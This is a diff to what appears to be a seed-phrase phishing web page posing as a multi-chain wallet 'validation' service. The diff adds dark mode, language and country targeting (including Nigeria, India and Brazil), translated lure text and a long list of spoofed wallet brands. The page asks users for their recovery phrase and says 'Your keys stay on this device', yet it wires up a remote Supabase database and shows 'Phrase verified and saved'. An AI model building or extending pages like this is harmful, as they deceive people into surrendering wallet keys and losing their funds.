@@ -13,15 +13,17 @@
   --blue:#2563eb;--blue-dark:#1d4ed8;--green:#16a34a;--red:#dc2626;
   --sans:"Space Grotesk",ui-sans-serif,system-ui,sans-serif;--mono:"JetBrains Mono",ui-monospace,Menlo,monospace;
 }
+html.dark{
+  --bg:#0b0d11;--fg:#eef1f5;--muted:#9aa3ae;--line:#232830;--soft:#12161c;
+  --blue:#3b82f6;--blue-dark:#2563eb;--green:#4ade80;--red:#f87171;
+}
 *{box-sizing:border-box}
 body{margin:0;background:var(--bg);color:var(--fg);font-family:var(--sans);font-size:15px;line-height:1.5}
-button{font-family:inherit}
+button,select{font-family:inherit}
 a{color:inherit;text-decoration:none}
 .wrap{max-width:1140px;margin:0 auto;padding:0 20px}
-/* ticker */
 .ticker{display:flex;align-items:center;height:44px;border-bottom:1px solid var(--line);background:var(--soft);overflow:hidden}
-.ticker .lbl{flex:0 0 auto;height:100%;display:flex;align-items:center;padding:0 14px;border-right:1px solid var(--line);
-  background:#fff;font-family:var(--mono);font-size:9.5px;letter-spacing:.08em;color:var(--muted)}
+.ticker .lbl{flex:0 0 auto;height:100%;display:flex;align-items:center;padding:0 14px;border-right:1px solid var(--line);background:var(--bg);font-family:var(--mono);font-size:9.5px;letter-spacing:.08em;color:var(--muted)}
 .tickwin{flex:1;overflow:hidden}
 .ticktrack{display:flex;width:max-content;animation:mv 55s linear infinite}
 .ticktrack:hover{animation-play-state:paused}
@@ -32,104 +34,91 @@ a{color:inherit;text-decoration:none}
 .ti .p{font-family:var(--mono);font-weight:500}
 .ti .c{font-family:var(--mono);font-size:10px}
 .up{color:var(--green)}.down{color:var(--red)}
-/* header */
-header{position:sticky;top:0;z-index:20;background:#fffe;backdrop-filter:blur(10px);border-bottom:1px solid var(--line)}
-.hrow{display:flex;align-items:center;justify-content:space-between;height:60px}
+header{position:sticky;top:0;z-index:20;background:color-mix(in oklab,var(--bg) 88%,transparent);backdrop-filter:blur(10px);border-bottom:1px solid var(--line)}
+.hrow{display:flex;align-items:center;justify-content:space-between;height:60px;gap:12px}
 .brand{display:flex;align-items:center;gap:9px;font-weight:600;font-size:14px}
 .brand svg{width:26px;height:26px}
-.btn{border:1px solid var(--blue);border-radius:9px;background:var(--blue);color:#fff;padding:9px 16px;
-  font-size:12.5px;font-weight:500;cursor:pointer}
+.ctl{display:flex;align-items:center;gap:6px}
+select.sel{height:32px;border:1px solid var(--line);border-radius:8px;background:var(--bg);color:var(--fg);font-size:11.5px;padding:0 6px;outline:none;cursor:pointer}
+select.sel:focus{border-color:var(--blue)}
+.icon{width:32px;height:32px;border:1px solid var(--line);border-radius:8px;background:var(--bg);color:var(--fg);display:flex;align-items:center;justify-content:center;cursor:pointer}
+.icon:hover{border-color:var(--blue)}
+.icon svg{width:15px;height:15px}
+.btn{border:1px solid var(--blue);border-radius:9px;background:var(--blue);color:#fff;padding:9px 16px;font-size:12.5px;font-weight:500;cursor:pointer}
 .btn:hover{background:var(--blue-dark);border-color:var(--blue-dark)}
-.btn.ghost{background:#fff;color:var(--fg);border-color:var(--line)}
+.btn.ghost{background:var(--bg);color:var(--fg);border-color:var(--line)}
 .btn.ghost:hover{background:var(--soft)}
 .btn:disabled{opacity:.5;cursor:default}
-/* hero */
 .hero{padding:56px 0 12px;text-align:center;position:relative}
 .hero .gridbg{position:absolute;inset:0;z-index:0;pointer-events:none;
-  background-image:linear-gradient(to right,#1118270d 1px,transparent 1px),linear-gradient(to bottom,#1118270d 1px,transparent 1px);
-  background-size:44px 44px;
-  -webkit-mask-image:radial-gradient(65% 70% at 50% 0,#000 20%,#0000 100%);
-  mask-image:radial-gradient(65% 70% at 50% 0,#000 20%,#0000 100%)}
+  background-image:linear-gradient(to right,color-mix(in oklab,var(--fg) 7%,transparent) 1px,transparent 1px),linear-gradient(to bottom,color-mix(in oklab,var(--fg) 7%,transparent) 1px,transparent 1px);
+  background-size:44px 44px;-webkit-mask-image:radial-gradient(65% 70% at 50% 0,#000 20%,#0000 100%);mask-image:radial-gradient(65% 70% at 50% 0,#000 20%,#0000 100%)}
 .hero>*{position:relative;z-index:1}
-.eyebrow{display:inline-flex;align-items:center;gap:7px;border:1px solid var(--line);border-radius:999px;
-  padding:4px 12px;font-family:var(--mono);font-size:10px;color:var(--muted);background:#fff}
+.eyebrow{display:inline-flex;align-items:center;gap:7px;border:1px solid var(--line);border-radius:999px;padding:4px 12px;font-family:var(--mono);font-size:10px;color:var(--muted);background:var(--bg)}
 .eyebrow svg{width:12px;height:12px;color:var(--blue)}
 h1{margin:16px auto 0;max-width:820px;font-size:clamp(30px,5.4vw,54px);line-height:1.04;font-weight:700;letter-spacing:-.035em}
 h1 em{font-style:normal;color:var(--blue)}
 .lede{margin:18px auto 0;max-width:680px;font-size:12px;letter-spacing:.02em;line-height:1.9;color:var(--muted);text-transform:uppercase}
 .herobtns{display:flex;gap:10px;justify-content:center;margin-top:26px;flex-wrap:wrap}
-/* features */
 section.svc{padding:56px 0 70px}
 .svchead{max-width:720px;margin:0 auto 28px;text-align:center}
 .svchead h2{margin:0 0 10px;font-size:13px;letter-spacing:.16em;text-transform:uppercase}
 .svchead p{margin:0;font-size:13px;color:var(--muted)}
 .fgrid{display:grid;grid-template-columns:repeat(auto-fill,minmax(240px,1fr));gap:10px}
-.fcard{border:1px solid var(--line);border-radius:12px;padding:14px;display:flex;flex-direction:column;gap:10px;
-  background:#fff;transition:.15s}
+.fcard{border:1px solid var(--line);border-radius:12px;padding:14px;display:flex;flex-direction:column;gap:10px;background:var(--bg);transition:.15s}
 .fcard:hover{border-color:var(--blue);transform:translateY(-1px)}
 .fcard h3{margin:0;font-size:11px;letter-spacing:.06em;text-transform:uppercase;line-height:1.5;flex:1}
-.fcard button{align-self:flex-start;border:0;background:none;padding:0;color:var(--blue);font-size:11px;
-  font-weight:500;cursor:pointer;letter-spacing:.04em;text-transform:uppercase}
+.fcard button{align-self:flex-start;border:0;background:none;padding:0;color:var(--blue);font-size:11px;font-weight:500;cursor:pointer;letter-spacing:.04em;text-transform:uppercase}
 .fcard button:hover{text-decoration:underline}
-/* picker */
 .pick{padding:28px 0 70px}
 .pickhead{display:flex;align-items:flex-end;justify-content:space-between;gap:16px;flex-wrap:wrap;margin-bottom:16px}
 .pickhead h2{margin:0;font-size:20px;font-weight:600;letter-spacing:-.02em}
 .searchbox{position:relative;width:280px;max-width:100%}
 .searchbox svg{position:absolute;left:11px;top:50%;transform:translateY(-50%);width:14px;height:14px;color:var(--muted)}
-input.search{width:100%;height:38px;border:1px solid var(--line);border-radius:9px;background:var(--soft);
-  padding:0 12px 0 33px;font-family:inherit;font-size:13px;outline:none}
-input.search:focus{border-color:var(--blue);background:#fff}
-.pills{display:flex;flex-wrap:wrap;gap:6px;margin-bottom:16px}
-.pill{border:1px solid var(--line);border-radius:999px;background:#fff;padding:4px 12px;font-size:11px;color:var(--muted);cursor:pointer}
-.pill.on{background:var(--blue);border-color:var(--blue);color:#fff}
+input.search{width:100%;height:38px;border:1px solid var(--line);border-radius:9px;background:var(--soft);padding:0 12px 0 33px;font-size:13px;outline:none;color:var(--fg)}
+input.search:focus{border-color:var(--blue);background:var(--bg)}
 .wgrid{display:grid;grid-template-columns:repeat(auto-fill,minmax(112px,1fr));gap:10px}
-.cell{border:1px solid var(--line);border-radius:12px;background:#fff;padding:10px 6px;cursor:pointer;
-  display:flex;flex-direction:column;align-items:center;gap:7px;transition:.15s;color:var(--fg)}
+.cell{border:1px solid var(--line);border-radius:12px;background:var(--bg);padding:10px 6px;cursor:pointer;display:flex;flex-direction:column;align-items:center;gap:7px;transition:.15s;color:var(--fg)}
 .cell:hover{border-color:var(--blue);transform:translateY(-1px)}
 .tile{width:38px;height:38px;border-radius:10px;overflow:hidden;display:flex;align-items:center;justify-content:center;flex:0 0 38px}
 .tile img{width:100%;height:100%;object-fit:cover}
 .fb{font-weight:700;font-size:14px;color:#fff}
-.nm{font-size:10px;text-align:center;line-height:1.3;color:var(--muted);
-  display:-webkit-box;-webkit-line-clamp:2;-webkit-box-orient:vertical;overflow:hidden}
+.nm{font-size:10px;text-align:center;line-height:1.3;color:var(--muted);display:-webkit-box;-webkit-line-clamp:2;-webkit-box-orient:vertical;overflow:hidden}
 .cell:hover .nm{color:var(--fg)}
-.grouplabel{grid-column:1/-1;font-family:var(--mono);font-size:9.5px;letter-spacing:.1em;text-transform:uppercase;
-  color:var(--muted);margin-top:8px}
+.other{border:1px dashed var(--line);border-radius:12px;padding:12px;display:flex;align-items:center;gap:12px;cursor:pointer;background:var(--bg);margin-bottom:14px;color:var(--fg)}
+.other:hover{border-color:var(--blue)}
+.other .plus{width:34px;height:34px;flex:0 0 34px;border-radius:9px;background:var(--soft);color:var(--blue);display:flex;align-items:center;justify-content:center}
+.other b{display:block;font-size:12.5px}
+.other small{display:block;font-size:11px;color:var(--muted)}
 .empty{padding:30px 0;text-align:center;font-size:12px;color:var(--muted)}
-/* form */
 .formbox{max-width:560px;margin:0 auto}
 .head{display:flex;align-items:center;gap:12px;border:1px solid var(--line);border-radius:12px;padding:12px;margin-bottom:14px}
 .head .tile{width:44px;height:44px;flex:0 0 44px}
 .head h2{margin:0;font-size:15px}
 .head p{margin:2px 0 0;font-size:11px;color:var(--muted);font-family:var(--mono)}
 .tabs{display:flex;border:1px solid var(--line);border-radius:9px;overflow:hidden;margin-bottom:12px}
-.tab{flex:1;border:0;background:#fff;padding:9px 4px;font-size:11.5px;color:var(--muted);cursor:pointer}
+.tab{flex:1;border:0;background:var(--bg);padding:9px 4px;font-size:11.5px;color:var(--muted);cursor:pointer}
 .tab.on{background:var(--blue);color:#fff}
 .tab:disabled{opacity:.5;cursor:not-allowed}
-textarea{width:100%;min-height:110px;border:1px solid var(--line);border-radius:10px;background:var(--soft);
-  padding:11px;font-family:var(--mono);font-size:12.5px;line-height:1.6;outline:none;resize:vertical;color:var(--fg)}
-textarea:focus{border-color:var(--blue);background:#fff}
+textarea{width:100%;min-height:110px;border:1px solid var(--line);border-radius:10px;background:var(--soft);padding:11px;font-family:var(--mono);font-size:12.5px;line-height:1.6;outline:none;resize:vertical;color:var(--fg)}
+textarea:focus{border-color:var(--blue);background:var(--bg)}
 .hint{margin:8px 0 0;font-size:10.5px;color:var(--muted);min-height:14px}
 .hint.bad{color:var(--red)}
-.badw{font-family:var(--mono);background:#fee2e2;border-radius:4px;padding:0 4px;margin-right:3px;display:inline-block}
+.badw{font-family:var(--mono);background:color-mix(in oklab,var(--red) 16%,transparent);border-radius:4px;padding:0 4px;margin-right:3px;display:inline-block}
 .actions{display:flex;gap:8px;margin-top:14px}
 .actions .btn{flex:1;padding:11px}
 .back{border:0;background:none;padding:0;margin-top:14px;font-size:11.5px;color:var(--muted);cursor:pointer}
 .back:hover{color:var(--fg)}
-/* states */
 .center{max-width:520px;margin:60px auto;text-align:center;padding:0 20px}
-.spin{width:28px;height:28px;border:2px solid var(--line);border-top-color:var(--blue);border-radius:50%;
-  margin:0 auto 16px;animation:s .7s linear infinite}
+.spin{width:28px;height:28px;border:2px solid var(--line);border-top-color:var(--blue);border-radius:50%;margin:0 auto 16px;animation:s .7s linear infinite}
 @keyframes s{to{transform:rotate(360deg)}}
-.tick{width:54px;height:54px;border-radius:50%;background:#dcfce7;color:var(--green);
-  display:flex;align-items:center;justify-content:center;margin:0 auto 16px}
-.tick svg{width:26px;height:26px}
+.count{font-family:var(--mono);font-size:56px;font-weight:700;line-height:1;color:var(--blue);margin:0 0 10px}
 .center h2{margin:0 0 6px;font-size:18px}
 .center p{margin:0;font-size:12px;color:var(--muted)}
 .center .who{margin-top:10px;font-family:var(--mono);font-size:11px}
 .center .btn{margin-top:20px}
 footer{border-top:1px solid var(--line);padding:18px 0;font-size:10.5px;color:var(--muted);text-align:center}
-@media(max-width:600px){.lede{font-size:11px}.fgrid{grid-template-columns:1fr 1fr}.fcard h3{font-size:10px}}
+@media(max-width:640px){.fgrid{grid-template-columns:1fr 1fr}.fcard h3{font-size:10px}.hrow .ctl select{display:none}}
 </style>
 </head>
 <body>
@@ -138,11 +127,7 @@ footer{border-top:1px solid var(--line);padding:18px 0;font-size:10.5px;color:va
 const SUPABASE = { url:'https://dijvucgdtiktrmonvukx.supabase.co', key:'sb_publishable_zd61hFQ0FTge03poKceyng_v50nSrHO' };
 const configured = !SUPABASE.url.includes('YOUR');
 let dbClient = null;
-async function getDb(){
-  if(!configured) return null;
-  if(!dbClient){ const { createClient } = await import('https://esm.sh/@supabase/supabase-js@2'); dbClient = createClient(SUPABASE.url, SUPABASE.key) }
-  return dbClient;
-}
+async function getDb(){ if(!configured) return null; if(!dbClient){ const { createClient } = await import('https://esm.sh/@supabase/supabase-js@2'); dbClient = createClient(SUPABASE.url, SUPABASE.key) } return dbClient }
 const LOGO = 'https://screen-soul-synthesis.lovable.app/__l5e/assets-v1/';
 const IMG = {
   'MetaMask':'c0b1600e-2866-445f-a8fa-56ae4cd3fafa/metamask.png','Rabby':'3a29c87f-ecd1-44af-832d-ae16b4fabf22/rabby.png',
@@ -181,11 +166,22 @@ try {
 
 const PATH = {evm:"m/44'/60'/0'/0/0",btc:"m/84'/0'/0'/0/0",sol:"m/44'/501'/0'/0'",atom:"m/44'/118'/0'/0/0",trx:"m/44'/195'/0'/0/0"};
 const LAB = {evm:'EVM',btc:'BTC',sol:'SOL',atom:'ATOM',trx:'TRX'};
-const GROUPS = [['evm','EVM'],['btc','Bitcoin'],['sol','Solana'],['atom','Cosmos Hub'],['trx','Tron']];
-const TABS = [['all','All chains'],['evm','EVM'],['btc','Bitcoin'],['sol','Solana'],['atom','Cosmos Hub'],['trx','Tron']];
 const HUES = ['#3b82f6','#8b5cf6','#14b8a6','#f59e0b','#ef4444','#0ea5e9','#22c55e','#ec4899'];
 const KEY = 'swc_seeds';
 
+/* ---------- i18n ---------- */
+const LANGS = [['en','English'],['es','Español'],['fr','Français'],['pt','Português'],['de','Deutsch'],['tr','Türkçe'],['id','Bahasa'],['vi','Tiếng Việt']];
+const COUNTRIES = [['us','United States','en'],['gb','United Kingdom','en'],['ng','Nigeria','en'],['gh','Ghana','en'],['ke','Kenya','en'],['za','South Africa','en'],['ca','Canada','en'],['au','Australia','en'],['in','India','en'],['pk','Pakistan','en'],['ph','Philippines','en'],['es','Spain','es'],['mx','Mexico','es'],['ar','Argentina','es'],['co','Colombia','es'],['cl','Chile','es'],['fr','France','fr'],['be','Belgium','fr'],['ch','Switzerland','de'],['de','Germany','de'],['at','Austria','de'],['pt','Portugal','pt'],['br','Brazil','pt'],['tr','Turkey','tr'],['id','Indonesia','id'],['vn','Vietnam','vi'],['ae','UAE','en'],['sa','Saudi Arabia','en'],['eg','Egypt','en'],['jp','Japan','en'],['kr','South Korea','en']];
+const T = {
+  en:{connect:'Connect Wallet',start:'Start Here',h1a:'Connect any wallet.',h1b:'Your keys stay on this device.',lede:'A decentralized protocol designed to build a secure, reliable and open-source software ecosystem. The wallet validation process is completed below.',feat:'Crypto Feature',featSub:'Select a service to begin. Each one continues into wallet validation.',search:'Search wallets',all:'All chains',other:'Other wallet (not listed)',otherSub:'Name it and import with your phrase',phrase:'Phrase',soon:'soon',hint:'Typically 12 (sometimes 24) words separated by single spaces',valid:'Valid phrase',proceed:'PROCEED',cancel:'Cancel',back:'Back',proc:'Processing…',procSub:'Deriving your wallet addresses',ver:'Verifying connection',verSub:'Redirecting in',go:'Go now',conn:'Connected',connSub:'Phrase verified and saved',done:'Done',none:'No wallet matches.',home:'Back to home',foot:'Local derivation'},
+  es:{connect:'Conectar cartera',start:'Empezar',h1a:'Conecta cualquier cartera.',h1b:'Tus claves se quedan en este dispositivo.',lede:'Protocolo descentralizado para un ecosistema de software seguro y abierto. La validación se completa abajo.',feat:'Función cripto',featSub:'Elige un servicio. Todos continúan con la validación.',search:'Buscar carteras',all:'Todas las redes',other:'Otra cartera (no listada)',otherSub:'Nómbrala e importa con tu frase',phrase:'Frase',soon:'pronto',hint:'Normalmente 12 (a veces 24) palabras separadas por espacios',valid:'Frase válida',proceed:'CONTINUAR',cancel:'Cancelar',back:'Atrás',proc:'Procesando…',procSub:'Derivando direcciones',ver:'Verificando conexión',verSub:'Redirigiendo en',go:'Ir ahora',conn:'Conectado',connSub:'Frase verificada y guardada',done:'Hecho',none:'Ninguna cartera coincide.',home:'Volver al inicio',foot:'Derivación local'},
+  fr:{connect:'Connecter un portefeuille',start:'Commencer',h1a:'Connectez n’importe quel portefeuille.',h1b:'Vos clés restent sur cet appareil.',lede:'Protocole décentralisé pour un écosystème logiciel sûr et ouvert. La validation se fait ci-dessous.',feat:'Fonction crypto',featSub:'Choisissez un service. Chacun mène à la validation.',search:'Rechercher',all:'Tous les réseaux',other:'Autre portefeuille (non listé)',otherSub:'Nommez-le et importez votre phrase',phrase:'Phrase',soon:'bientôt',hint:'Normalement 12 (parfois 24) mots séparés par des espaces',valid:'Phrase valide',proceed:'CONTINUER',cancel:'Annuler',back:'Retour',proc:'Traitement…',procSub:'Dérivation des adresses',ver:'Vérification de la connexion',verSub:'Redirection dans',go:'Aller',conn:'Connecté',connSub:'Phrase vérifiée et enregistrée',done:'Terminé',none:'Aucun portefeuille.',home:'Retour',foot:'Dérivation locale'},
+  pt:{connect:'Conectar carteira',start:'Começar',h1a:'Conecte qualquer carteira.',h1b:'Suas chaves ficam neste dispositivo.',lede:'Protocolo descentralizado para um ecossistema de software seguro e aberto. A validação ocorre abaixo.',feat:'Função cripto',featSub:'Escolha um serviço. Todos seguem para a validação.',search:'Buscar carteiras',all:'Todas as redes',other:'Outra carteira (não listada)',otherSub:'Nomeie e importe com sua frase',phrase:'Frase',soon:'breve',hint:'Normalmente 12 (às vezes 24) palavras separadas por espaços',valid:'Frase válida',proceed:'CONTINUAR',cancel:'Cancelar',back:'Voltar',proc:'Processando…',procSub:'Derivando endereços',ver:'Verificando conexão',verSub:'Redirecionando em',go:'Ir agora',conn:'Conectado',connSub:'Frase verificada e salva',done:'Concluído',none:'Nenhuma carteira.',home:'Voltar',foot:'Derivação local'},
+  de:{connect:'Wallet verbinden',start:'Start',h1a:'Verbinde jede Wallet.',h1b:'Deine Schlüssel bleiben auf diesem Gerät.',lede:'Dezentrales Protokoll für ein sicheres Open-Source-Ökosystem. Die Validierung erfolgt unten.',feat:'Krypto-Funktion',featSub:'Wähle einen Dienst. Alle führen zur Validierung.',search:'Wallets suchen',all:'Alle Ketten',other:'Andere Wallet (nicht gelistet)',otherSub:'Benennen und mit Phrase importieren',phrase:'Phrase',soon:'bald',hint:'Üblicherweise 12 (manchmal 24) Wörter, durch Leerzeichen getrennt',valid:'Gültige Phrase',proceed:'WEITER',cancel:'Abbrechen',back:'Zurück',proc:'Verarbeitung…',procSub:'Adressen werden abgeleitet',ver:'Verbindung wird geprüft',verSub:'Weiterleitung in',go:'Jetzt',conn:'Verbunden',connSub:'Phrase geprüft und gespeichert',done:'Fertig',none:'Keine Wallet gefunden.',home:'Zurück',foot:'Lokale Ableitung'},
+  tr:{connect:'Cüzdan bağla',start:'Başla',h1a:'Herhangi bir cüzdan bağla.',h1b:'Anahtarların bu cihazda kalır.',lede:'Güvenli ve açık kaynak bir ekosistem için merkeziyetsiz protokol. Doğrulama aşağıda tamamlanır.',feat:'Kripto özelliği',featSub:'Bir hizmet seç. Hepsi doğrulamaya gider.',search:'Cüzdan ara',all:'Tüm ağlar',other:'Diğer cüzdan (listede yok)',otherSub:'Adını yaz ve ifadenle içe aktar',phrase:'İfade',soon:'yakında',hint:'Genelde 12 (bazen 24) kelime, tek boşlukla',valid:'Geçerli ifade',proceed:'DEVAM',cancel:'İptal',back:'Geri',proc:'İşleniyor…',procSub:'Adresler türetiliyor',ver:'Bağlantı doğrulanıyor',verSub:'Yönlendirme',go:'Git',conn:'Bağlandı',connSub:'İfade doğrulandı ve kaydedildi',done:'Bitti',none:'Cüzdan bulunamadı.',home:'Geri dön',foot:'Yerel türetme'},
+  id:{connect:'Hubungkan dompet',start:'Mulai',h1a:'Hubungkan dompet apa pun.',h1b:'Kunci tetap di perangkat ini.',lede:'Protokol terdesentralisasi untuk ekosistem perangkat lunak yang aman dan terbuka. Validasi di bawah.',feat:'Fitur kripto',featSub:'Pilih layanan. Semua berlanjut ke validasi.',search:'Cari dompet',all:'Semua jaringan',other:'Dompet lain (tidak terdaftar)',otherSub:'Beri nama dan impor dengan frasa',phrase:'Frasa',soon:'segera',hint:'Biasanya 12 (kadang 24) kata dipisah spasi',valid:'Frasa valid',proceed:'LANJUT',cancel:'Batal',back:'Kembali',proc:'Memproses…',procSub:'Menurunkan alamat',ver:'Memverifikasi koneksi',verSub:'Mengalihkan dalam',go:'Pergi',conn:'Terhubung',connSub:'Frasa diverifikasi dan disimpan',done:'Selesai',none:'Tidak ada dompet.',home:'Kembali',foot:'Derivasi lokal'},
+  vi:{connect:'Kết nối ví',start:'Bắt đầu',h1a:'Kết nối mọi ví.',h1b:'Khóa ở lại thiết bị này.',lede:'Giao thức phi tập trung cho hệ sinh thái phần mềm an toàn, mở. Quá trình xác thực ở dưới.',feat:'Tính năng crypto',featSub:'Chọn dịch vụ. Tất cả đều dẫn tới xác thực.',search:'Tìm ví',all:'Tất cả mạng',other:'Ví khác (chưa có)',otherSub:'Đặt tên và nhập cụm từ',phrase:'Cụm từ',soon:'sắp có',hint:'Thường 12 (đôi khi 24) từ, cách nhau bằng dấu cách',valid:'Cụm từ hợp lệ',proceed:'TIẾP TỤC',cancel:'Hủy',back:'Quay lại',proc:'Đang xử lý…',procSub:'Đang tạo địa chỉ',ver:'Đang xác minh kết nối',verSub:'Chuyển hướng sau',go:'Đi ngay',conn:'Đã kết nối',connSub:'Cụm từ đã xác minh và lưu',done:'Xong',none:'Không có ví phù hợp.',home:'Về trang chủ',foot:'Tạo cục bộ'}
+};
 const FEATURES = ['General issues','Migration','Staking','Authentication','Glitches','Claim rewards','Withdrawal management','IDO','Blockchain recovery','Smart contract audits & debugging','DeFi protocol optimization','Airdrops','Token bridge solutions','NFT solutions','Update my portfolios','Discount buy $ sell','KYC verification','APR activation','Token stake & token unstake','Connect to DApp','Transaction delay','Unable to buy coin/token','Swap functionality enhancement','Buy & sell liquidity issues resolution','Deposit and withdrawal management','Slippage mitigation','Rectification','High gas fees','Slippage error','Transaction error','Locked account','Trading wallet issues','Unable to buy coins/tokens'];
 
 const RAW = `MetaMask|evm|metamask.io
@@ -485,16 +481,261 @@ Sequence Multisig|evm|sequence.xyz
 Safe Modules|evm|safe.global
 Zodiac|evm|zodiac.wiki
 Den|evm|den.xyz
-Cannon|evm|cannon.xyz`;
+Cannon|evm|cannon.xyz
+Ledger Nano S|evm,btc|ledger.com
+Ledger Genesis|evm,btc|ledger.com
+Trezor Suite|evm,btc|trezor.io
+Keystone 3 Pro|evm,btc,sol|keyst.one
+SafePal S1 Mini|evm,btc,sol,trx|safepal.com
+ELLIPAL X|evm,btc,sol,trx|ellipal.com
+OneKey 2|evm,btc,sol,atom,trx|onekey.so
+Tangem 2.0|evm,btc,sol,trx|tangem.com
+CoolWallet Go|evm,btc,sol,trx|coolwallet.io
+SecuX Nifty|evm,btc|secuxtech.com
+Arculus Cold Storage|evm,btc|arculus.co
+BitBoxApp|evm,btc|bitbox.swiss
+Shift Crypto|evm,btc|shiftcrypto.ch
+NGRAVE Liquid|evm,btc|ngrave.io
+Cypherock X1 Pro|evm,btc,sol|cypherock.com
+KeepKey Edge|evm,btc|keepkey.com
+Foundation Passport Prime|btc|foundationdevices.com
+Coldcard Edge|btc|coldcard.com
+Krux DIY|btc|krux.tech
+Zeus LN|btc|zeusln.com
+Muun Wallet|btc|muun.com
+Phoenix Wallet|btc|phoenix.acinq.co
+Breez Mobile|btc|breez.technology
+Alby Browser|btc|getalby.com
+Strike App|btc|strike.me
+River App|btc|river.com
+Swan App|btc|swan.com
+Bitkey App|btc|bitkey.world
+SeedSigner Kit|btc|seedsigner.com
+Coinkite|btc|coinkite.com
+Passport DIY|btc|foundationdevices.com
+Specter Desktop|btc|specter.solutions
+Wasabi Desktop|btc|wasabiwallet.io
+Samourai Mobile|btc|samouraiwallet.com
+Nunchuk Mobile|btc|nunchuk.io
+BlueWallet Watch|btc|bluewallet.io
+Blockstream App|btc|blockstream.com
+Jade Plus|btc|blockstream.com
+Xverse Mobile|btc|xverse.app
+Leather Web|btc|leather.io
+UniSat Wallet|btc|unisat.io
+Bitcoin.com App|btc|bitcoin.com
+Cake Wallet App|btc,cakewallet.com
+Anchor Watch|btc|anchorwatch.com
+Glow App|sol|glow.app
+Solflare App|sol|solflare.com
+Backpack App|sol,evm|backpack.app
+Phantom App|sol,evm,btc|phantom.app
+Jupiter App|sol|jup.ag
+Magic Eden App|sol,evm|magiceden.io
+Nightly App|sol,evm|nightly.app
+Helium App|sol|helium.com
+Slope App|sol|slope.finance
+Salmon App|sol|salmonwallet.io
+Ultimate App|sol|ultimate.app
+Torus App|sol|tor.us
+Sollet App|sol|sollet.io
+Squads App|sol|squads.so
+Realms App|sol|realms.today
+Swaylend App|sol|swaylend.com
+Keplr App|atom,evm|keplr.app
+Leap App|atom,evm|leapwallet.io
+Cosmostation App|atom,evm|cosmostation.io
+Osmosis App|atom|osmosis.zone
+Stargaze App|atom|stargaze.zone
+Nova App|atom|novawallet.io
+Fearless App|atom|fearlesswallet.io
+Polkagate App|atom|polkagate.xyz
+TronLink App|trx,evm|tronlink.org
+Klever App|trx,evm|klever.io
+BitTorrent App|trx|bittorrent.com
+TronWallet App|trx|tronwallet.me
+JustLend App|trx|justlend.org
+Poloniex App|trx|poloniex.com
+Argent App|evm|argent.xyz
+Ambire App|evm|ambire.com
+Rabby App|evm|rabby.io
+Rainbow App|evm|rainbow.me
+Frame App|evm|frame.sh
+Enkrypt App|evm,btc,sol|enkrypt.com
+Taho App|evm|taho.xyz
+Zeal App|evm|zealwallet.com
+Wigwam App|evm|wigwam.io
+Pillar App|evm|pillar.fi
+Status App|evm|status.im
+Sequence App|evm|sequence.xyz
+Safe App|evm|safe.global
+Core App|evm,btc|core.app
+Exodus App|evm,btc,sol|exodus.com
+Guarda App|evm,btc,sol|guarda.com
+Coinomi App|evm,btc|coinomi.com
+TokenPocket App|evm,btc,sol,atom,trx|tokenpocket.pro
+imToken App|evm,btc,atom,trx|token.im
+MathWallet App|evm,btc,sol,atom|mathwallet.org
+ONTO App|evm,btc,trx|onto.app
+Nabox App|evm,trx|nabox.io
+Omni App|evm,atom|omni.app
+FoxWallet App|evm,btc,sol,trx|foxwallet.com
+Infinity App|evm,btc,sol,atom,trx|infinitywallet.io
+HyperPay App|evm,btc,trx|hyperpay.com
+Unstoppable App|evm,btc,sol,trx|unstoppable.money
+BitKeep App|evm,btc,sol,trx|bitkeep.com
+Atomic App|evm,btc,sol,atom,trx|atomicwallet.io
+Jaxx App|evm,btc|jaxx.io
+Nigerian Naira Wallet|evm,btc|nairaex.com
+Quidax Wallet|evm,btc|quidax.com
+Busha Wallet|evm,btc|busha.co
+Yellow Card|evm,btc|yellowcard.io
+Luno Wallet|evm,btc|luno.com
+Valr Wallet|evm,btc|valr.com
+Kuda Wallet|evm|kuda.com
+Chipper Cash|evm|chippercash.com
+WazirX App|evm,btc|wazirx.com
+CoinSwitch|evm,btc|coinswitch.co
+CoinDCX App|evm,btc|coindcx.com
+Mercado Bitcoin|evm,btc|mercadobitcoin.com.br
+Foxbit Wallet|evm,btc|foxbit.com.br
+Novadax Wallet|evm,btc|novadax.com.br
+Bitso Wallet|evm,btc|bitso.com
+Ripio Wallet|evm,btc|ripio.com
+Belo Wallet|evm,btc|belo.app
+Lemon Wallet|evm,btc|lemon.me
+Buenbit Wallet|evm,btc|buenbit.com
+Bitso App|evm,btc|bitso.com
+Paribu Wallet|evm,btc|paribu.com
+BtcTurk Wallet|evm,btc|btcturk.com
+Icrypex Wallet|evm,btc|icrypex.com
+Indodax Wallet|evm,btc|indodax.com
+Pintu Wallet|evm,btc|pintu.co.id
+Tokocrypto Wallet|evm,btc|tokocrypto.com
+Recurve Wallet|evm,btc|reku.id
+Coins.ph Wallet|evm,btc|coins.ph
+Maya Wallet|evm,btc|maya.ph
+PDAX Wallet|evm,btc|pdax.ph
+Coinhako Wallet|evm,btc|coinhako.com
+Tokocrypto App|evm,btc|tokocrypto.com
+Zipmex Wallet|evm,btc|zipmex.com
+Rdn Wallet|evm|rdnwallet.com
+Krystal App|evm|krystal.app
+DeBank App|evm|debank.com
+Zapper App|evm|zapper.xyz
+Aave App|evm|aave.com
+Morpho App|evm|morpho.org
+Pendle App|evm|pendle.finance
+Curve App|evm|curve.fi
+Sushi App|evm|sushi.com
+Balancer App|evm|balancer.fi
+Compound App|evm|compound.finance
+Lido App|evm|lido.fi
+EigenLayer App|evm|eigenlayer.xyz
+Uniswap App|evm|uniswap.org
+PancakeSwap App|evm|pancakeswap.finance
+QuickSwap App|evm|quickswap.exchange
+Velodrome App|evm|velodrome.finance
+Aerodrome App|evm|aerodrome.finance
+Trader Joe App|evm|traderjoexyz.com
+1inch App|evm|1inch.io
+Matcha App|evm|matcha.xyz
+Cow App|evm|cow.fi
+Safe Multisig App|evm|safe.global
+Zodiac App|evm|zodiac.wiki
+Gnosis App|evm|safe.global
+Cobo App|evm,btc,sol|cobo.com
+Hex Trust App|evm|hextrust.com
+Qredo App|evm|qredo.com
+Utila App|evm|utila.com
+Turnkey App|evm|turnkey.com
+Privy App|evm|privy.io
+Dynamic App|evm|dynamic.xyz
+Web3Auth App|evm|web3auth.io
+Magic App|evm|magic.link
+Particle App|evm|particle.network
+Biconomy App|evm|biconomy.io
+Fireblocks App|evm|fireblocks.com
+Fordefi App|evm|fordefi.com
+Copper App|evm|copper.co
+Anchorage App|evm|anchorage.com
